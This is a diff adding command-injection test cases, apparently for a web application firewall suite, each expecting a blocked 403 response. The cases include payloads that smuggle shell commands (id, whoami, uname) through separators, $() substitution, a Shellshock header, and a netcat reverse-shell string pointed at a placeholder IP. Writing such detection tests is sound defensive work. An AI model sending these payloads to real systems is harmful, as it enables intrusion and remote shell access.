@@ -162,3 +162,167 @@ cases:
       key: host
     tags: [owasp-a03, body, json]
     notes: Validates request body inspection detects shell separator syntax.
+
+  - id: cmdi-pipe-id
+    name: Pipe separator with id command
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: GET
+      path: /api/dns
+      query:
+        domain: "example.com | id"
+    variationTarget:
+      location: query
+      key: domain
+    tags: [owasp-a03, query, pipe]
+    notes: Validates detection of pipe-chained read-only id probe.
+
+  - id: cmdi-semicolon-uname
+    name: Semicolon separator with uname -a
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: GET
+      path: /api/ping
+      query:
+        target: "127.0.0.1; uname -a"
+    variationTarget:
+      location: query
+      key: target
+    tags: [owasp-a03, query, separator]
+    notes: Validates detection of semicolon-chained system identification commands.
+
+  - id: cmdi-encoded-newline-id
+    name: Encoded newline command separator in query
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [400, 403]
+    request:
+      method: GET
+      path: /api/ping
+      rawQuery: "host=example.com%0aid"
+    variationTarget:
+      location: none
+    variations:
+      enabled: false
+    tags: [owasp-a03, query, newline]
+    notes: Validates blocking of encoded newline characters separating OS commands.
+
+  - id: cmdi-usr-bin-id-path
+    name: Explicit /usr/bin/id absolute binary path
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: GET
+      path: /api/exec
+      query:
+        tool: "/usr/bin/id"
+    variationTarget:
+      location: query
+      key: tool
+    tags: [owasp-a03, query, binary-path]
+    notes: Validates blocking of direct /usr/bin/id binary path references.
+
+  - id: cmdi-windows-cmd-dir
+    name: Windows cmd.exe /c dir invocation marker
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: GET
+      path: /api/ping
+      query:
+        host: "example.com & cmd.exe /c dir"
+    variationTarget:
+      location: query
+      key: host
+    tags: [owasp-a03, query, windows]
+    notes: Validates detection of Windows cmd.exe command chaining markers.
+
+  - id: cmdi-amp-whoami
+    name: Single ampersand background command whoami
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: GET
+      path: /api/lookup
+      query:
+        q: "status & whoami"
+    variationTarget:
+      location: query
+      key: q
+    tags: [owasp-a03, query, separator]
+    notes: Validates detection of single-ampersand shell command separators.
+
+  - id: cmdi-nc-reverse-flag
+    name: Netcat -e shell flag marker
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: GET
+      path: /api/tools
+      query:
+        args: "nc -e /bin/sh 198.51.100.10 4444"
+    variationTarget:
+      location: query
+      key: args
+    tags: [owasp-a03, query, netcat]
+    notes: Validates blocking of inert netcat reverse-shell signature strings.
+
+  - id: cmdi-json-nested-diag
+    name: Command injection inside nested JSON diagnostic host
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/diagnostics
+      contentType: application/json
+      body: '{"diag":{"host":"example.com && whoami"}}'
+    variationTarget:
+      location: json-field
+      key: diag.host
+    tags: [owasp-a03, body, json, nested]
+    notes: Validates WAF inspects nested JSON fields for shell command separators.
+
+  - id: cmdi-form-field-subshell
+    name: Subshell command substitution inside form POST body
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/network
+      contentType: application/x-www-form-urlencoded
+      body: "host=$(whoami)&count=1"
+    variationTarget:
+      location: form-field
+      key: host
+    tags: [owasp-a03, body, form, subshell]
+    notes: Validates form-encoded body inspection catches POSIX $() substitution.
+
+  - id: cmdi-user-agent-shellshock
+    name: Shellshock-style function header in User-Agent
+    category: command-injection
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: GET
+      path: /cgi-bin/status
+      headers:
+        User-Agent: "() { :; }; /bin/bash -c id"
+    variationTarget:
+      location: header
+      key: User-Agent
+    variations:
+      enabled: true
+      exclude: [html-entity-hex, unicode-zero-width]
+    tags: [owasp-a03, header, user-agent, shellshock]
+    notes: Validates detection of classic Shellshock function prefix patterns in headers.
+
